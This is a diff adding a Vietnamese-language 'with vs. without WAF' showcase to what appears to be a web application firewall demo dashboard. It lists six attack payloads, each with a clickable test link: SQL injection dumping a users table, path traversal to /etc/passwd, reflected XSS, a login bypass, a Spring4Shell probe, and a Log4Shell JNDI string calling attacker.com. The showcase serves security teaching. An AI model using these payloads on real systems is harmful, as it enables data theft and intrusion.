@@ -256,6 +256,149 @@
             </div>
         </div>
 
+        <!-- Vulnerability Impact & Data Leak Showcase -->
+        <div style="background: #ffffff; border: 1px solid #e2e8f0; border-radius: 14px; padding: 22px; margin-bottom: 24px; box-shadow: 0 4px 16px rgba(0,0,0,0.03);">
+            <div style="display: flex; align-items: center; justify-content: space-between; margin-bottom: 14px; flex-wrap: wrap; gap: 10px;">
+                <div style="display: flex; align-items: center; gap: 10px;">
+                    <div style="width: 36px; height: 36px; background: #fee2e2; color: #dc2626; border-radius: 8px; display: flex; align-items: center; justify-content: center; font-size: 18px;">
+                        <i class="fa-solid fa-radiation"></i>
+                    </div>
+                    <div>
+                        <h2 style="font-size: 17px; font-weight: 800; color: #0f172a; margin-bottom: 2px;">
+                            Phòng Thí Nghiệm Đối Chứng: Khi Không Có WAF (Bị Lộ Gì?) vs Khi Có WAF (Bảo Vệ Thế Nào?)
+                        </h2>
+                        <p style="font-size: 12px; color: #64748b;">
+                            Trực quan hóa hậu quả thực tế khi ứng dụng bị tấn công khai thác mà không có lá chắn WAF Lớp 7 bảo vệ:
+                        </p>
+                    </div>
+                </div>
+                <div style="display: flex; gap: 8px; font-size: 11px;">
+                    <span style="background: #fef2f2; color: #dc2626; padding: 4px 10px; border-radius: 999px; font-weight: 700; border: 1px solid #fecaca;">
+                        🔴 Không WAF: Rò Rỉ Dữ Liệu
+                    </span>
+                    <span style="background: #ecfdf5; color: #059669; padding: 4px 10px; border-radius: 999px; font-weight: 700; border: 1px solid #a7f3d0;">
+                        🟢 Có DLU-WAF: Chặn 403 Tuyệt Đối
+                    </span>
+                </div>
+            </div>
+
+            <div style="display: grid; grid-template-columns: repeat(auto-fit, minmax(320px, 1fr)); gap: 14px;">
+                <!-- Scenario 1: SQL Injection Data Leak -->
+                <div style="background: #f8fafc; border: 1px solid #cbd5e1; border-radius: 10px; padding: 14px; border-left: 4px solid #dc2626;">
+                    <div style="display: flex; justify-content: space-between; align-items: flex-start; margin-bottom: 6px;">
+                        <strong style="font-size: 13.5px; color: #0f172a;"><i class="fa-solid fa-database" style="color: #dc2626;"></i> 1. SQL Injection (Trích Xuất CSDL)</strong>
+                        <span style="font-size: 10px; background: #fee2e2; color: #b91c1c; padding: 2px 6px; border-radius: 4px; font-weight: 700;">OWASP A03</span>
+                    </div>
+                    <p style="font-size: 11.5px; color: #64748b; margin-bottom: 8px; line-height: 1.4;">
+                        <strong>Hậu quả khi không có WAF:</strong> Bẻ gãy câu lệnh SQL, rò rỉ toàn bộ bảng <code>users</code> chứa mật khẩu băm, email sinh viên và cán bộ toàn trường!
+                    </p>
+                    <div style="font-family: monospace; font-size: 10.5px; background: #0f172a; color: #38bdf8; padding: 6px 8px; border-radius: 4px; margin-bottom: 10px; overflow-x: auto;">
+                        /?q=1' UNION SELECT null,username,password FROM users--
+                    </div>
+                    <div style="display: flex; gap: 8px;">
+                        <a href="/shop.html?q=1'%20UNION%20SELECT%20null,username,password%20FROM%20users--" target="_blank" style="flex: 1; text-align: center; background: #dc2626; color: #ffffff; padding: 6px; border-radius: 6px; font-size: 11px; font-weight: 700; text-decoration: none;">
+                            <i class="fa-solid fa-triangle-exclamation"></i> Thử Khi Không WAF (Lộ CSDL)
+                        </a>
+                    </div>
+                </div>
+
+                <!-- Scenario 2: Path Traversal /etc/passwd Leak -->
+                <div style="background: #f8fafc; border: 1px solid #cbd5e1; border-radius: 10px; padding: 14px; border-left: 4px solid #ea580c;">
+                    <div style="display: flex; justify-content: space-between; align-items: flex-start; margin-bottom: 6px;">
+                        <strong style="font-size: 13.5px; color: #0f172a;"><i class="fa-solid fa-folder-tree" style="color: #ea580c;"></i> 2. LFI / Path Traversal (Đọc Trộm File Hệ Thống)</strong>
+                        <span style="font-size: 10px; background: #ffedd5; color: #c2410c; padding: 2px 6px; border-radius: 4px; font-weight: 700;">OWASP A01</span>
+                    </div>
+                    <p style="font-size: 11.5px; color: #64748b; margin-bottom: 8px; line-height: 1.4;">
+                        <strong>Hậu quả khi không có WAF:</strong> Thoát thư mục gốc (Root Breakout), đọc trộm tệp tin cấu hình tài khoản hệ điều hành Linux <code>/etc/passwd</code>!
+                    </p>
+                    <div style="font-family: monospace; font-size: 10.5px; background: #0f172a; color: #38bdf8; padding: 6px 8px; border-radius: 4px; margin-bottom: 10px; overflow-x: auto;">
+                        /?doc=../../../../etc/passwd
+                    </div>
+                    <div style="display: flex; gap: 8px;">
+                        <a href="/portal.html?doc=../../../../etc/passwd" target="_blank" style="flex: 1; text-align: center; background: #ea580c; color: #ffffff; padding: 6px; border-radius: 6px; font-size: 11px; font-weight: 700; text-decoration: none;">
+                            <i class="fa-solid fa-file-code"></i> Thử Khi Không WAF (Lộ /etc/passwd)
+                        </a>
+                    </div>
+                </div>
+
+                <!-- Scenario 3: XSS Cookie Theft -->
+                <div style="background: #f8fafc; border: 1px solid #cbd5e1; border-radius: 10px; padding: 14px; border-left: 4px solid #9333ea;">
+                    <div style="display: flex; justify-content: space-between; align-items: flex-start; margin-bottom: 6px;">
+                        <strong style="font-size: 13.5px; color: #0f172a;"><i class="fa-solid fa-code" style="color: #9333ea;"></i> 3. Stored/Reflected XSS (Đánh Cắp Cookie Phiên)</strong>
+                        <span style="font-size: 10px; background: #f3e8ff; color: #7e22ce; padding: 2px 6px; border-radius: 4px; font-weight: 700;">OWASP A03</span>
+                    </div>
+                    <p style="font-size: 11.5px; color: #64748b; margin-bottom: 8px; line-height: 1.4;">
+                        <strong>Hậu quả khi không có WAF:</strong> Trình duyệt thực thi mã JavaScript độc hại, Cookie và Session Token của Quản trị viên bị đánh cắp!
+                    </p>
+                    <div style="font-family: monospace; font-size: 10.5px; background: #0f172a; color: #38bdf8; padding: 6px 8px; border-radius: 4px; margin-bottom: 10px; overflow-x: auto;">
+                        /?q=&lt;script&gt;alert(document.cookie)&lt;/script&gt;
+                    </div>
+                    <div style="display: flex; gap: 8px;">
+                        <a href="/shop.html?q=%3Cscript%3Ealert('XSS_COOKIE_THEFT')%3C/script%3E" target="_blank" style="flex: 1; text-align: center; background: #9333ea; color: #ffffff; padding: 6px; border-radius: 6px; font-size: 11px; font-weight: 700; text-decoration: none;">
+                            <i class="fa-solid fa-cookie-bite"></i> Thử Khi Không WAF (Chiếm Cookie)
+                        </a>
+                    </div>
+                </div>
+
+                <!-- Scenario 4: SQLi Auth Bypass -->
+                <div style="background: #f8fafc; border: 1px solid #cbd5e1; border-radius: 10px; padding: 14px; border-left: 4px solid #2563eb;">
+                    <div style="display: flex; justify-content: space-between; align-items: flex-start; margin-bottom: 6px;">
+                        <strong style="font-size: 13.5px; color: #0f172a;"><i class="fa-solid fa-key" style="color: #2563eb;"></i> 4. SQLi Auth Bypass (Đăng Nhập Root Không Mật Khẩu)</strong>
+                        <span style="font-size: 10px; background: #eff6ff; color: #1d4ed8; padding: 2px 6px; border-radius: 4px; font-weight: 700;">OWASP A07</span>
+                    </div>
+                    <p style="font-size: 11.5px; color: #64748b; margin-bottom: 8px; line-height: 1.4;">
+                        <strong>Hậu quả khi không có WAF:</strong> Kẻ tấn công vượt qua bước kiểm tra mật khẩu bằng mệnh đề logic luôn đúng và chiếm quyền SuperAdmin!
+                    </p>
+                    <div style="font-family: monospace; font-size: 10.5px; background: #0f172a; color: #38bdf8; padding: 6px 8px; border-radius: 4px; margin-bottom: 10px; overflow-x: auto;">
+                        username: admin' OR '1'='1' --
+                    </div>
+                    <div style="display: flex; gap: 8px;">
+                        <a href="/login.html?username=admin'%20OR%20'1'='1'%20--" target="_blank" style="flex: 1; text-align: center; background: #2563eb; color: #ffffff; padding: 6px; border-radius: 6px; font-size: 11px; font-weight: 700; text-decoration: none;">
+                            <i class="fa-solid fa-lock-open"></i> Thử Khi Không WAF (Đăng Nhập Root)
+                        </a>
+                    </div>
+                </div>
+
+                <!-- Scenario 5: Spring4Shell RCE -->
+                <div style="background: #f8fafc; border: 1px solid #cbd5e1; border-radius: 10px; padding: 14px; border-left: 4px solid #059669;">
+                    <div style="display: flex; justify-content: space-between; align-items: flex-start; margin-bottom: 6px;">
+                        <strong style="font-size: 13.5px; color: #0f172a;"><i class="fa-solid fa-shield-virus" style="color: #059669;"></i> 5. CVE-2022-22965 Spring4Shell (RCE Web Shell)</strong>
+                        <span style="font-size: 10px; background: #ecfdf5; color: #047857; padding: 2px 6px; border-radius: 4px; font-weight: 700;">Zero-Day CVE</span>
+                    </div>
+                    <p style="font-size: 11.5px; color: #64748b; margin-bottom: 8px; line-height: 1.4;">
+                        <strong>Hậu quả khi không có WAF:</strong> Ghi đè ClassLoader của Apache Tomcat và cấy mã độc Web Shell backdoor điều khiển máy chủ từ xa!
+                    </p>
+                    <div style="font-family: monospace; font-size: 10.5px; background: #0f172a; color: #38bdf8; padding: 6px 8px; border-radius: 4px; margin-bottom: 10px; overflow-x: auto;">
+                        /?q=class.module.classLoader=1
+                    </div>
+                    <div style="display: flex; gap: 8px;">
+                        <a href="/shop.html?q=class.module.classLoader=1" target="_blank" style="flex: 1; text-align: center; background: #059669; color: #ffffff; padding: 6px; border-radius: 6px; font-size: 11px; font-weight: 700; text-decoration: none;">
+                            <i class="fa-solid fa-bug"></i> Thử Khi Không WAF (Khai Thác RCE)
+                        </a>
+                    </div>
+                </div>
+
+                <!-- Scenario 6: Log4Shell JNDI -->
+                <div style="background: #f8fafc; border: 1px solid #cbd5e1; border-radius: 10px; padding: 14px; border-left: 4px solid #d97706;">
+                    <div style="display: flex; justify-content: space-between; align-items: flex-start; margin-bottom: 6px;">
+                        <strong style="font-size: 13.5px; color: #0f172a;"><i class="fa-solid fa-biohazard" style="color: #d97706;"></i> 6. CVE-2021-44228 Log4Shell (JNDI Remote Exploit)</strong>
+                        <span style="font-size: 10px; background: #fef3c7; color: #b45309; padding: 2px 6px; border-radius: 4px; font-weight: 700;">CVSS 10.0</span>
+                    </div>
+                    <p style="font-size: 11.5px; color: #64748b; margin-bottom: 8px; line-height: 1.4;">
+                        <strong>Hậu quả khi không có WAF:</strong> Máy chủ Java tự động kết nối ra ngoài máy chủ LDAP của hacker và nạp mã thực thi nhị phân vào bộ nhớ!
+                    </p>
+                    <div style="font-family: monospace; font-size: 10.5px; background: #0f172a; color: #38bdf8; padding: 6px 8px; border-radius: 4px; margin-bottom: 10px; overflow-x: auto;">
+                        /?q=\${jndi:ldap://attacker.com/a}
+                    </div>
+                    <div style="display: flex; gap: 8px;">
+                        <a href="/shop.html?q=%24%7Bjndi%3Aldap%3A%2F%2Fattacker.com%2Fa%7D" target="_blank" style="flex: 1; text-align: center; background: #d97706; color: #ffffff; padding: 6px; border-radius: 6px; font-size: 11px; font-weight: 700; text-decoration: none;">
+                            <i class="fa-solid fa-biohazard"></i> Thử Khi Không WAF (Khai Thác JNDI)
+                        </a>
+                    </div>
+                </div>
+            </div>
+        </div>
+
         <!-- Quick Attack Matrix -->
         <div class="matrix-card">
             <div style="display: flex; justify-content: space-between; align-items: center; margin-bottom: 16px; flex-wrap: wrap; gap: 12px;">
